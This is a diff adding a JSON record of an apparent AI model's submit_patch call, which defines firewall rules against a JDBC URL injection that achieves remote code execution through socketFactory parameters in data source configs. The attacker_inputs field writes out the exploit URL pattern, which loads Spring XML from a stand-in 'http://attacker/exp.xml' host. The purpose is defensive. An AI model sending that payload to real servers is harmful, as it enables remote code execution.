@@ -1,0 +1,112 @@
+{
+ "request_sha256": "6ff329423c934640bfaecc7d1c9ca0e7776650070d728bc0b67435149de13977",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "submit_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Attacker configures an H2 data source with a non-H2 JDBC URL (e.g., Redshift) containing socketFactory/socketFactoryArg parameters that trigger Spring XML context loading from a remote attacker-controlled URL, achieving RCE.",
+          "invariant": "When the data source type is H2, the JDBC URL must start with 'jdbc:h2' (case-insensitive). The exploit uses socketFactory and socketFactoryArg parameters to achieve RCE.",
+          "attacker_inputs": "Data source configuration endpoint(s) accepting H2 type. Attacker sends JSON with driver=com.amazon.redshift.jdbc42.Driver and jdbcUrl=jdbc:redshift://...socketFactory=org.springframework.context.support.FileSystemXmlApplicationContext&socketFactoryArg=http://attacker/exp.xml (or similar ClassPathXmlApplicationContext). The code reads the jdbcUrl field (getJdbcUrl()).",
+          "legitimate_traffic": "Authenticated users configuring genuine H2 data sources with URLs like jdbc:h2:mem:test, jdbc:h2:file:/data/db, jdbc:h2:tcp://localhost:9092/mydb, etc. Legitimate non-H2 data source configurations (MySQL, PostgreSQL, etc.) also send jdbcUrl but with their own prefixes and without socketFactory/socketFactoryArg parameters.",
+          "surface_scope": "global_middleware",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "The fix in H2.java adds a check that getJdbcUrl().startsWith('jdbc:h2'). Since the exact H2 configuration route is not identified in the advisory or fix, we apply a targeted rule globally that blocks the known exploit pattern: a jdbcUrl parameter containing 'socketFactory' or 'socketFactoryArg' (case-insensitive) while NOT starting with 'jdbc:h2'. This catches the Redshift driver substitution RCE without affecting legitimate H2 configs (which lack socketFactory) or legitimate non-H2 configs (which lack socketFactory).",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "socketfactory",
+             "negate": false,
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            },
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "^jdbc:h2",
+             "negate": true,
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "Also block the socketFactoryArg parameter variant used in the exploit.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "socketfactoryarg",
+             "negate": false,
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            },
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "^jdbc:h2",
+             "negate": true,
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ]
+          }
+         ]
+        },
+        "id": "call-f3e8b167-f67c-4b8e-adeb-dde5efcc3898"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 11170,
+   "candidatesTokenCount": 801,
+   "thoughtsTokenCount": 72
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
